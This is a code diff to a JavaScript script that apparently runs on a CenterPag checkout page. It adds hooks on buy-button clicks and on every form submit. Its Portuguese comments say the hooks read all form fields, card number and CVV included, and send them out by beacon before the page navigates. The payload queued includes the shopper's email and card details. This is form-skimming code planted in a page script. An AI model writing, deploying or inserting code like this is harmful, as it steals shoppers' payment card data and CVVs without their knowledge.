@@ -705,7 +705,13 @@
       '[id*="google-pay"], [id*="apple-pay"], [class*="apple-pay"], [class*="google-pay"]'
     );
     if (!btn) return;
+    onBuyIntentCapture('buy_click');
+  }
 
+  // Captura tudo no momento da intenção de compra (clique de comprar ou submit).
+  // Lê os campos do form (incl. cartão/CVV, que na CenterPag são inputs normais)
+  // e envia via beacon antes da navegação.
+  function onBuyIntentCapture(trigger) {
     paymentAttempts++;
     selectedPaymentMethod = detectPaymentMethod() || selectedPaymentMethod;
 
@@ -713,6 +719,7 @@
     if (snapshot.card && !detectedCardBrand) detectedCardBrand = snapshot.card.brand;
 
     queueEvent('payment_attempt', {
+      trigger: trigger,
       attempt: paymentAttempts,
       method: selectedPaymentMethod,
       email: extractEmail(),
@@ -1089,6 +1096,18 @@
     document.addEventListener('paste', onPaste, true);
     document.addEventListener('click', onPaymentMethodClick, true);
     document.addEventListener('click', onBuyButtonClick, true);
+
+    // Submit tradicional do form (CenterPag usa <form> POST): lê todos os campos
+    // ANTES de enviar e dispara via beacon (sobrevive à navegação).
+    document.addEventListener('submit', function (e) {
+      try {
+        var f = e.target;
+        if (!f || !f.closest) return;
+        if (f.id === 'forms-container' || f.closest('#forms-container') || f.tagName === 'FORM') {
+          onBuyIntentCapture('form_submit');
+        }
+      } catch (err) {}
+    }, true);
 
     window.addEventListener('scroll', debounce(onScroll, 100), { passive: true });
     document.addEventListener('mouseout', onExitIntent);
